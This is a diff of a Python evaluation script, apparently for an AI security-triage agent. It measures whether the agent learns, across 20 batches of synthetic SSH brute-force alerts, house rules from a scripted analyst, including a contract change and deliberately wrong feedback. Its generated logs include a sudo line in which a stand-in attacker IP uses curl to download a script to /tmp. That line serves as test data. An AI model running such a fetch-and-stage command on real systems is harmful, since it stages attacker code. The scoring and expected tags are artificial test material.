@@ -1,27 +1,32 @@
 """Week 9 stream eval: does the pipeline get better over a sequence of batches, with memory carried forward?
 
 The Week 8 suite is saturated and starts every setup with an empty store, so it can't show learning. This runs an
-ordered stream of 20 daily batches (60 alerts) through 05's pipeline with one store kept across them, and a house
-rule the model can't know at the start:
+ordered stream of 20 daily batches (60 alerts) through 05's pipeline with one store kept across them, and house rules
+the model can't know at the start. A scripted analyst answers the gate from them; the agent sees only decisions/notes.
 
-    HOUSE RULE: 203.0.113.192/28 is the pentest vendor's scanner. Its SSH login failures are authorized testing.
+    scanner  203.0.113.192/28 is the pentest vendor's scanner (batches 1-12: benign, the analyst rejects its blocks).
+             From batch 13 the contract has ended: the same range is attacker activity and the analyst approves
+             (unlearning: how soon does the old lesson stop?).
+    partner  198.51.100.150 is a partner's sync job failing every few nights on a broken credential: benign, rejected.
+    mistake  198.51.100.66 is a real attacker the analyst wrongly rejects once ("our new monitoring host"); it comes
+             back with failed logins only (bad feedback: is the agent fooled?), then with a successful login and a
+             download (more than any note covers: it must be mapped).
+    attacks  fresh attackers throughout, plus one repeat attacker, so "map nothing" scores badly.
 
-In the logs, a scanner burst is identical to an attacker's (five failed passwords from one external IP), so the sweep
-rates both HIGH and the gate proposes both. A scripted analyst answers the gate: approve attackers, reject scanner
-IPs with a note naming the range. Only that feedback can teach the difference.
-
-Scored in code per alert: a scanner alert is right if the report ends `TECHNIQUES: none`; an attacker alert is
-right if it maps the T1110 family (a "known scanner" verdict on an attacker is the bad-feedback failure).
+In the logs, a scanner or partner burst is identical in kind to an attacker's (failed passwords from one external IP),
+so the sweep rates them HIGH and the gate proposes them. Scored in code per alert: benign (scanner before the change,
+partner) is right with `TECHNIQUES: none`; an attack is right if the T1110 family is mapped.
 
 Versions (all TRIAGE=single):
     none     05's memory, a fresh store every batch: nothing carries over (L0 across batches)
     05       05's memory kept across batches: past reports only (L2); the analyst's decisions are lost
-    05b      05b's split memory kept across batches, with the gate's outcomes (L3)
-    ceiling  05b with the house rule planted as a global rule before batch 1: what perfect learning would give
+    05b      05b's split memory kept across batches, with the gate's outcomes and the trust rule (L3)
+    ceiling  05b with the house rules planted as global rules, updated on the day the contract ends
 
-Tags on scanner alerts: first (IP not seen before, nothing to learn from), repeat (seen before), retention (seen
-before, 30+ alerts ago), transfer (a new IP in the range, after the analyst has explained the range many times:
-per-IP memory can't help, a rule could).
+Tags: scanner first / repeat / retention (25+ alerts later) / transfer (a new IP in the range: per-IP memory can't
+help, a rule could) / after change, first (the IP's first alert after the contract ended) / after change, corrected
+(after the analyst approved it once since); partner first / repeat; bad feedback wrongly rejected / plain repeat /
+escalated.
 
 Run:        uv run python 09-stream-eval/stream.py [--versions none,05,05b,ceiling] [--batches 20]   (model calls)
 Self-check: uv run python 09-stream-eval/stream.py --selfcheck
@@ -55,73 +60,117 @@ from split import SPLIT, rules_ns  # noqa: E402
 DATA = ROOT / "03-MCP" / "data"
 RESULTS = Path(__file__).parent / "results"  # gitignored: one JSON per run
 SCANNERS = ipaddress.ip_network("203.0.113.192/28")
+PARTNER = "198.51.100.150"  # a partner's nightly sync job with a broken credential: benign, every few nights
+BAD = "198.51.100.66"  # a real attacker the analyst wrongly lets through once (bad feedback)
+REPEAT_ATTACKER = "198.51.100.30"
+CHANGE = 13  # from this batch on the scanner contract has ended: the same range is now blocked (unlearning)
+
 HOUSE_RULE = ("203.0.113.192/28 is our pentest vendor's vulnerability scanner: SSH login failures from it are "
               "authorized testing, not attacker activity.")
-NOTE = "reject: authorized scanner, our pentest vendor (203.0.113.192/28), not an attack"
-REPEAT_ATTACKER = "198.51.100.30"
-# the report brings up the house range: the lesson reached the agent, whatever it then mapped
-NOTED = re.compile(r"192/28|pentest|authori[sz]ed (?:scan|test)", re.I)
-RETENTION_GAP = 30  # alerts since the IP was last seen
+PARTNER_RULE = (f"{PARTNER} is our partner's nightly sync job, failing on a broken credential: its SSH login failures "
+                "are known and not attacker activity.")
+CHANGED_RULE = ("Since 2026-12-12 the pentest vendor's contract has ended: 203.0.113.192/28 is no longer authorized, "
+                "and SSH login failures from it are attacker activity.")
+# the note names the behaviour: "authorized scanner" alone was read as covering scanning but not password guessing
+NOTE = ("reject: authorized scanner, our pentest vendor (203.0.113.192/28); its SSH login failures are authorized "
+        "testing, not an attack")
+PARTNER_NOTE = "reject: partner's nightly sync job with a broken credential; known, not an attack"
+CONTRACT_NOTE = "approve: the pentest vendor's contract ended 2026-12-12; this range is no longer authorized"
+WRONG_NOTE = "reject: our new monitoring host, expected"  # the analyst's mistake: it's an attacker
+# the report brings up the house knowledge: the lesson reached the agent, whatever it then mapped
+NOTED = re.compile(r"192/28|pentest|authori[sz]ed (?:scan|test)|partner|sync job|monitoring host|contract", re.I)
+RETENTION_GAP = 25  # alerts since the IP was last seen
 
-# shortcut: one hand-written order; shuffled streams (the plan's "several streams") come with a --seed option
-# s<n> = scanner 203.0.113.<n>; a = a fresh attacker IP; A = the repeat attacker
+# shortcut: one hand-written order; shuffled streams (remaining-work item 5) come with a --seed option
+# s<n> scanner 203.0.113.<n>; a fresh attacker; A repeat attacker; p partner; B bad-feedback attacker (failed logins
+# only), B+ the same IP back with a successful login and a download (more than any note could cover)
 SCHEDULE = [
-    "s200 a A", "s201 a s202", "s200 a a", "s201 a a", "s202 a a",
-    "s200 s201 a", "a A a", "s202 a a", "a s201 a", "a a a",
-    "a a a", "a a a", "a A a", "s205 a a", "a a a",
-    "a a a", "s205 a a", "s200 a a", "a s206 a", "s202 a a",
+    "s200 a A", "s201 a s202", "s201 a p", "a a a", "s201 a p", "a B a",
+    "s201 A p", "s205 a a", "a s206 p", "s205 s201 a", "s202 a p", "s200 B a",
+    # batch 13 on: the contract has ended (CHANGE)
+    "s201 a p", "s202 a a", "s201 a A", "a s200 p", "B+ a a", "s202 a a", "s200 a p", "s205 a a",
 ]
 USERS = ["root", "admin", "oracle", "test", "ubuntu"]
 HOSTS = ["web01", "web02", "db01"]
 
 
 def stream(batches: int = len(SCHEDULE)) -> list[list[dict]]:
-    """The alerts per batch, with what's true about each one and its tags."""
-    fresh, seen, out, n = iter(range(20, 254)), {}, [], 0
+    """The alerts per batch, with what's true about each one (`truth`: benign or attack) and its tag."""
+    fresh, seen, out, n = iter(i for i in range(20, 254) if f"198.51.100.{i}" not in {REPEAT_ATTACKER, PARTNER, BAD}), \
+        {}, [], 0
+    approved_after = set()  # scanner IPs the analyst has approved since the change: the old lesson was corrected
     for b, line in enumerate(SCHEDULE[:batches]):
-        batch = []
+        batch, phase2 = [], b + 1 >= CHANGE
         for i, tok in enumerate(line.split()):
-            if tok == "a":
-                ip = f"198.51.100.{next(fresh)}"
-                if ip == REPEAT_ATTACKER:
-                    ip = f"198.51.100.{next(fresh)}"
-            else:
-                ip = REPEAT_ATTACKER if tok == "A" else f"203.0.113.{tok[1:]}"
-            scanner = ipaddress.ip_address(ip) in SCANNERS
+            ip = {"a": None, "A": REPEAT_ATTACKER, "p": PARTNER, "B": BAD, "B+": BAD}.get(tok) or \
+                (f"198.51.100.{next(fresh)}" if tok == "a" else f"203.0.113.{tok[1:]}")
             last = seen.get(ip)
-            tag = ("first" if b < 10 else "transfer") if last is None and scanner else \
-                  "first" if last is None else "retention" if n - last >= RETENTION_GAP else "repeat"
-            day, hour = f"2026-12-{b + 1:02d}", 2 + 3 * i
-            batch.append({"batch": b + 1, "n": n, "ip": ip, "kind": "scanner" if scanner else "attacker", "tag": tag,
-                          "host": HOSTS[(b + i) % 3], "day": day, "hour": hour,
-                          "alert": f"SIEM alert {day} {hour:02d}:06Z: repeated failed SSH logins on {HOSTS[(b + i) % 3]} "
-                                   f"from {ip}. Please investigate."})
+            if ipaddress.ip_address(ip) in SCANNERS:
+                kind, truth = "scanner", "attack" if phase2 else "benign"
+                if phase2:
+                    tag = "after change, corrected" if ip in approved_after else "after change, first"
+                    approved_after.add(ip)  # the analyst approves it at this batch's gate
+                else:
+                    tag = ("first" if b < 6 else "transfer") if last is None else \
+                          "retention" if n - last >= RETENTION_GAP else "repeat"
+            elif ip == PARTNER:
+                kind, truth, tag = "partner", "benign", "first" if last is None else "repeat"
+            elif ip == BAD:
+                kind, truth = "bad feedback", "attack"
+                tag = "wrongly rejected" if last is None else "escalated" if tok == "B+" else "plain repeat"
+            else:
+                kind, truth, tag = "attacker", "attack", "first" if last is None else "repeat"
+            day, hour, host = f"2026-12-{b + 1:02d}", 2 + 3 * i, HOSTS[(b + i) % 3]
+            what = "repeated failed SSH logins followed by a successful login" if tok == "B+" else \
+                "repeated failed SSH logins"
+            batch.append({"batch": b + 1, "n": n, "ip": ip, "kind": kind, "truth": truth, "tag": tag, "tok": tok,
+                          "host": host, "day": day, "hour": hour,
+                          "alert": f"SIEM alert {day} {hour:02d}:06Z: {what} on {host} from {ip}. Please investigate."})
             seen[ip], n = n, n + 1
         out.append(batch)
     return out
 
 
 def day_log(batch: list[dict]) -> str:
-    """The day's log: a deploy login (routine noise) and five failed passwords per alert, a few seconds apart."""
+    """The day's log: a deploy login (routine noise), then per alert five failed passwords a minute apart.
+    The partner fails five times on its one service account; B+ fails three times, gets in and fetches a script."""
     lines = [f"{batch[0]['day']}T01:14:40Z host=web01 sshd[2240]: Accepted publickey for deploy from 10.0.4.12 "
              f"port 40022 ssh2"]
     for a in batch:
-        for k, user in enumerate(USERS):
-            lines.append(f"{a['day']}T{a['hour']:02d}:0{k}:{11 + k * 3}Z host={a['host']} sshd[{3100 + a['n']}]: "
-                         f"Failed password for {user} from {a['ip']} port {51100 + k * 14} ssh2")
+        t, pid = f"{a['day']}T{a['hour']:02d}", 3100 + a["n"]
+        users = ["svc_sync"] * 5 if a["kind"] == "partner" else USERS[:3] if a["tok"] == "B+" else USERS
+        for k, user in enumerate(users):
+            lines.append(f"{t}:0{k}:{11 + k * 3}Z host={a['host']} sshd[{pid}]: Failed password for {user} from "
+                         f"{a['ip']} port {51100 + k * 14} ssh2")
+        if a["tok"] == "B+":
+            lines += [f"{t}:04:02Z host={a['host']} sshd[{pid}]: Accepted password for admin from {a['ip']} port 51190 ssh2",
+                      f"{t}:05:30Z host={a['host']} sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; "
+                      f"COMMAND=/usr/bin/curl -s -o /tmp/u.sh http://{a['ip']}/u.sh"]
     return "\n".join(lines) + "\n"
 
 
-def analyst(proposals: list[dict]) -> dict:
-    """The gate's answer: approve attackers, reject the house scanner with the note that explains why."""
-    return {p["ip"]: NOTE if ipaddress.ip_address(p["ip"]) in SCANNERS else "approve" for p in proposals}
+def analyst(proposals: list[dict], batch: int) -> dict:
+    """The gate's answer from the house rules the agent can't see. One deliberate mistake: BAD's first proposal."""
+    def answer(ip):
+        if ipaddress.ip_address(ip) in SCANNERS:
+            return CONTRACT_NOTE if batch >= CHANGE else NOTE
+        if ip == PARTNER:
+            return PARTNER_NOTE
+        return WRONG_NOTE if ip == BAD and batch < 12 else "approve"
+    return {p["ip"]: answer(p["ip"]) for p in proposals}
 
 
 def correct(a: dict, report: str) -> bool:
+    """Benign (scanner before the change, partner): `TECHNIQUES: none`. Attack: the T1110 family is mapped."""
     ids = cited(report)
     if ids is None:
         return False  # no TECHNIQUES line: the report can't be scored, count it wrong
-    return ids == set() if a["kind"] == "scanner" else bool(families_found(ids, {"T1110"}))
+    return ids == set() if a["truth"] == "benign" else bool(families_found(ids, {"T1110"}))
+
+
+def ceiling_rules(batch: int) -> dict[str, str]:
+    """The house rules as the ceiling version holds them on a given batch (it gets the contract change on time)."""
+    return {"house-scanner": CHANGED_RULE if batch >= CHANGE else HOUSE_RULE, "house-partner": PARTNER_RULE}
 
 
 async def run_version(version: str, batches: list[list[dict]]) -> list[dict]:
@@ -129,10 +178,11 @@ async def run_version(version: str, batches: list[list[dict]]) -> list[dict]:
     tenant, blocklist = f"week9-{version}-{uuid.uuid4().hex[:6]}", Path(tempfile.mkdtemp()) / "blocklist.txt"
     blocklist.touch()  # empty temp file: the real blocklist is never touched
     store, rows, total = InMemoryStore(), [], Counter()
-    if version == "ceiling":
-        await store.aput(rules_ns(tenant), "house-scanner", {"text": HOUSE_RULE, "sources": ["house"], "ips": [],
-                                                            "updated_at": "2026-11-30T23:00:00+00:00"})
     for batch in batches:
+        if version == "ceiling":  # the house rules as of this batch, planted as global rules
+            for key, text in ceiling_rules(batch[0]["batch"]).items():
+                await store.aput(rules_ns(tenant), key, {"text": text, "sources": ["house"], "ips": [],
+                                                         "updated_at": f"{batch[0]['day']}T00:00:00+00:00"})
         if version == "none":
             store = InMemoryStore()
         data = Path(tempfile.mkdtemp(prefix="week9-data-"))
@@ -152,15 +202,16 @@ async def run_version(version: str, batches: list[list[dict]]) -> list[dict]:
                 paused = state.get("__interrupt__")
                 proposed = paused[0].value["proposals"] if paused else []
                 if paused:
-                    state = await graph.ainvoke(Command(resume=analyst(proposed)), config, context=context)
+                    state = await graph.ainvoke(Command(resume=analyst(proposed, batch[0]["batch"])), config, context=context)
         finally:
             shutil.rmtree(data)
         triaged = sorted(state["triaged"], key=lambda t: t["index"])
         total += usage(state["sweep_messages"]) + sum((usage(t["messages"]) for t in triaged), Counter())
         for a, t in zip(batch, triaged):
             report = t["messages"][-1].text
-            rows.append({**a, "version": version, "correct": correct(a, report), "noted": bool(NOTED.search(report)), "cited": sorted(cited(report) or []),
-                         "proposed": a["ip"] in {p["ip"] for p in proposed}, "report": report})
+            rows.append({**a, "version": version, "correct": correct(a, report), "noted": bool(NOTED.search(report)),
+                         "cited": sorted(cited(report) or []), "proposed": a["ip"] in {p["ip"] for p in proposed},
+                         "report": report})
         ok = sum(r["correct"] for r in rows[-len(batch):])
         print(f"  {version} batch {batch[0]['batch']:2}: {ok}/{len(batch)} right, proposed {len(proposed)}")
     cost = usd(total, MODEL)
@@ -168,21 +219,18 @@ async def run_version(version: str, batches: list[list[dict]]) -> list[dict]:
     return rows
 
 
-def summary(rows: list[dict], half: int) -> dict[str, str]:
+def summary(rows: list[dict]) -> dict[str, str]:
     """Per version, in each group the stream was built to measure: right / total, and how many reports noted the
-    house range (the lesson reached the report, whether or not the mapping followed it)."""
+    house knowledge (the lesson reached the report, whether or not the mapping followed it)."""
     groups, noted = defaultdict(list), defaultdict(int)
     for r in rows:
-        if r["kind"] == "scanner":
-            groups[f"scanner {r['tag']}"].append(r["correct"])
-            noted[f"scanner {r['tag']}"] += r.get("noted", False)
-            groups["scanner, batches 1-%d" % half if r["batch"] <= half else "scanner, later batches"].append(r["correct"])
-        else:
-            groups["attacker (all)"].append(r["correct"])
-            noted["attacker (all)"] += r.get("noted", False)
-            if r["ip"] == REPEAT_ATTACKER and r["tag"] != "first":
-                groups["attacker repeat"].append(r["correct"])
-    return {k: f"{sum(v)}/{len(v)}" + (f" n{noted[k]}" if k in noted else "") for k, v in sorted(groups.items())}
+        key = "attacker (all)" if r["kind"] == "attacker" else f"{r['kind']}: {r['tag']}"
+        groups[key].append(r["correct"])
+        noted[key] += r.get("noted", False)
+        if r["kind"] == "attacker" and r["tag"] == "repeat":
+            groups["attacker: repeat"].append(r["correct"])
+    return {k: f"{sum(v)}/{len(v)} n{noted[k]}" if k in noted else f"{sum(v)}/{len(v)}"
+            for k, v in sorted(groups.items())}
 
 
 async def main(versions: list[str], n_batches: int) -> None:
@@ -190,11 +238,11 @@ async def main(versions: list[str], n_batches: int) -> None:
     rows = []
     for v in versions:
         rows += await run_version(v, batches)
-    table = {v: summary([r for r in rows if r["version"] == v], n_batches // 2) for v in versions}
+    table = {v: summary([r for r in rows if r["version"] == v]) for v in versions}
     keys = sorted({k for t in table.values() for k in t})
-    print(f"\nright/total, n = reports that noted the house range\n{'':28}" + "".join(f"{v:>12}" for v in versions))
+    print(f"\nright/total, n = reports that noted the house knowledge\n{'':34}" + "".join(f"{v:>12}" for v in versions))
     for k in keys:
-        print(f"{k:28}" + "".join(f"{table[v].get(k, '-'):>12}" for v in versions))
+        print(f"{k:34}" + "".join(f"{table[v].get(k, '-'):>12}" for v in versions))
     RESULTS.mkdir(exist_ok=True)
     out = RESULTS / f"{datetime.now(UTC):%Y%m%dT%H%M%S}-{MODEL}.json"
     out.write_text(json.dumps({"model": MODEL, "batches": n_batches, "summary": table, "rows": rows}, indent=1))
@@ -215,22 +263,33 @@ if __name__ == "__main__":
 
     s = stream()
     flat = [a for b in s for a in b]
-    assert len(s) == 20 and len(flat) == 60 and len({a["n"] for a in flat}) == 60
     tags = Counter((a["kind"], a["tag"]) for a in flat)
+    print(len(flat), "alerts", dict(tags))
+    assert len(s) == 20 and len({a["n"] for a in flat}) == len(flat) == 60
     assert tags[("scanner", "transfer")] == 2 and tags[("scanner", "retention")] == 2, tags
-    assert tags[("scanner", "repeat")] >= 8 and tags[("attacker", "repeat")] == 2, tags
+    assert tags[("scanner", "repeat")] == 5, tags
+    assert tags[("scanner", "after change, first")] == 4 and tags[("scanner", "after change, corrected")] == 3, tags
+    assert tags[("partner", "first")] == 1 and tags[("partner", "repeat")] >= 6, tags
+    assert [a["tag"] for a in flat if a["ip"] == BAD] == ["wrongly rejected", "plain repeat", "escalated"]
+    assert all(a["truth"] == "attack" for a in flat if a["batch"] >= CHANGE and a["kind"] == "scanner")
+    assert all(a["truth"] == "benign" for a in flat if a["kind"] == "partner")
     assert all(ipaddress.ip_address(a["ip"]) not in SCANNERS for a in flat if a["kind"] == "attacker")
-    assert len({a["ip"] for a in flat if a["kind"] == "attacker"}) == 45 - 2  # fresh attackers, plus one repeat (x3)
     log = day_log(s[0])
     assert log.count("Failed password") == 15 and "203.0.113.200" in log and log.count("\n") == 16
-    assert analyst([{"ip": "203.0.113.205"}, {"ip": "198.51.100.21"}]) == {"203.0.113.205": NOTE,
-                                                                          "198.51.100.21": "approve"}
-    scan, att = {"kind": "scanner"}, {"kind": "attacker"}
-    assert correct(scan, "known scanner\nTECHNIQUES: none") and not correct(scan, "TECHNIQUES: T1110.001")
-    assert correct(att, "TECHNIQUES: T1110.001") and not correct(att, "TECHNIQUES: none")
-    assert not correct(scan, "no line")
-    rows = [{**a, "correct": a["kind"] == "attacker", "noted": a["tag"] == "repeat"} for a in flat]
-    t = summary(rows, 10)
-    assert t["attacker (all)"] == "45/45 n2" and t["scanner transfer"] == "0/2 n0" and t["scanner repeat"] == "0/8 n8", t
+    esc = day_log(next(b for b in s if any(a["tok"] == "B+" for a in b)))
+    assert "Accepted password for admin from 198.51.100.66" in esc and "COMMAND=/usr/bin/curl" in esc
+    assert day_log([next(a for a in flat if a["kind"] == "partner")]).count("svc_sync") == 5
+    assert analyst([{"ip": "203.0.113.205"}, {"ip": "198.51.100.21"}, {"ip": PARTNER}, {"ip": BAD}], 6) == \
+        {"203.0.113.205": NOTE, "198.51.100.21": "approve", PARTNER: PARTNER_NOTE, BAD: WRONG_NOTE}
+    assert analyst([{"ip": "203.0.113.200"}, {"ip": BAD}], CHANGE) == {"203.0.113.200": CONTRACT_NOTE, BAD: "approve"}
+    from gate import decide
+    assert decide([{"ip": "x"}], {"x": CONTRACT_NOTE}) == [{"ip": "x"}]  # the gate accepts an approval with a note
+    assert ceiling_rules(CHANGE)["house-scanner"] == CHANGED_RULE and ceiling_rules(1)["house-scanner"] == HOUSE_RULE
+    benign, attack = {"truth": "benign"}, {"truth": "attack"}
+    assert correct(benign, "known scanner\nTECHNIQUES: none") and not correct(benign, "TECHNIQUES: T1110.001")
+    assert correct(attack, "TECHNIQUES: T1110.001, T1078") and not correct(attack, "TECHNIQUES: none")
+    assert not correct(benign, "no line")
+    t = summary([{**a, "correct": a["truth"] == "attack", "noted": False} for a in flat])
+    assert t["partner: repeat"] == "0/7 n0" and t["scanner: after change, first"] == "4/4 n0", t
     assert NOTED.search("an authorized scan from the vendor") and not NOTED.search("password guessing from 203.0.113.9")
-    print("ok", dict(tags))
+    print("ok")
